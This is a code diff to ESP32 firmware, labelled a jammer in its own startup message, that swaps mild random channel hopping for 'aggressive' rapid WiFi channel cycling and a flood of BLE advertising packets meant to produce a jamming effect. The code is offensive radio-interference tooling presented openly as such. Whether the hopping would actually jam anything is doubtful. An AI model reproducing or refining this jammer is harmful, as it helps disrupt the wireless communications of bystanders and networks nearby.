@@ -18,7 +18,6 @@ void setWiFiChannel(int channel) {
 void setBLEAdvertisingChannel(int channel) {
   // BLE advertising channels are fixed: 37, 38, 39
   // We simulate channel hopping by enabling/disabling advertising on these channels
-  // This is a simplified example; real BLE channel control is limited
   esp_ble_gap_stop_advertising();
   esp_ble_adv_params_t adv_params = {};
   adv_params.adv_int_min = 0x20;
@@ -32,53 +31,31 @@ void setBLEAdvertisingChannel(int channel) {
   Serial.println(channel + 37);
 }
 
-void two() {
-  if (flagv == 0) {
-    ch1 += 1;
-  } else {
-    ch1 -= 1;
+void floodBLEAdvertising() {
+  // Flood BLE advertising channels with continuous advertising packets
+  for (int i = 0; i < 3; i++) {
+    setBLEAdvertisingChannel(i);
+    delay(10); // short delay to keep advertising on each channel
   }
-
-  if (flag == 0) {
-    ch += 1;
-  } else {
-    ch -= 1;
-  }
-
-  if (ch1 > 3) {
-    flagv = 1;
-    ch1 = 3;
-  } else if (ch1 < 1) {
-    flagv = 0;
-    ch1 = 1;
-  }
-
-  if (ch > 13) {
-    flag = 1;
-    ch = 13;
-  } else if (ch < 1) {
-    flag = 0;
-    ch = 1;
-  }
-
-  setWiFiChannel(ch);
-  setBLEAdvertisingChannel(ch1 - 1);
 }
 
-void one() {
-  int randomWiFiChannel = random(1, 14);
-  setWiFiChannel(randomWiFiChannel);
+void rapidChannelHop() {
+  // Rapidly hop WiFi and BLE channels with minimal delay
+  ch++;
+  if (ch > 13) ch = 1;
+  setWiFiChannel(ch);
 
-  int randomBLEChannel = random(1, 4);
-  setBLEAdvertisingChannel(randomBLEChannel - 1);
+  ch1++;
+  if (ch1 > 3) ch1 = 1;
+  setBLEAdvertisingChannel(ch1 - 1);
 
-  delayMicroseconds(random(60));
+  delay(5); // small delay to allow jamming effect
 }
 
 void setup() {
   Serial.begin(115200);
   delay(1000);
-  Serial.println("Starting ESP32 jammer with WiFi and BLE");
+  Serial.println("Starting ESP32 jammer with aggressive WiFi and BLE jamming");
 
   esp_bt_controller_mem_release(ESP_BT_MODE_CLASSIC_BT);
 
@@ -107,7 +84,7 @@ void setup() {
   esp_wifi_start();
 
   // Initialize channels
-  ch = 6;
+  ch = 1;
   ch1 = 1;
   flag = 0;
   flagv = 0;
@@ -117,8 +94,7 @@ void setup() {
 }
 
 void loop() {
-  // Call one() or two() to perform jamming behavior
-  one();
-  // two();
-  // delay(10);
+  // Aggressive jamming: rapid channel hopping + BLE advertising flood
+  rapidChannelHop();
+  floodBLEAdvertising();
 }
